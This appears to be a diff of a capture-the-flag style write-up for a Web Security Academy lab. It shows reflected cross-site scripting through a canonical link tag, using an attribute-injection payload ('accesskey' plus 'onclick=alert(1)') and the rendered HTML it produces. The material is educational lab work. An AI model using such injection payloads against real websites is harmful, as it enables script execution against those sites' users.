@@ -2,13 +2,14 @@
 
 First I inspected the site saw the `canonical` is stored in the `<link>` tag.
 
+<img width="800" height="730" alt="link-tag-pic" src="https://github.com/user-attachments/assets/c3c7bf46-da65-4288-8b55-1ad294e12d02" />
 
 Then I searched a string by adding `?` :
 ```http
 https://0a9b006a04007cf7809e03aa00a90018.web-security-academy.net/?hello
 ```
 
-It also stored in the `href` :
+It also got stored in the `href` :
 ```http
 <link rel="canonical" href="https://0a9b006a04007cf7809e03aa00a90018.web-security-academy.net/?hello">
 ```
@@ -25,9 +26,13 @@ Decoded payload is : `'accesskey='x'onclick='alert(1)`
 - `onclick='alert(1)'` adds a click handler.
 - Angle brackets (`< >`) are HTML-encoded by the site, so we can't close the tag or inject a new element.
 
+After hitting enter lab solved and saw how it stored:
+```http
+<link rel="canonical" href="https://0a9b006a04007cf7809e03aa00a90018.web-security-academy.net/?" accesskey="x" onclick="alert(1)">
+```
 In chrome press:
 
 - On Windows: ALT+SHIFT+X
 - On MacOS: CTRL+ALT+X
-- On Linux: Alt+X
+- On Linux: Alt+X  
 To see the alert trigger.
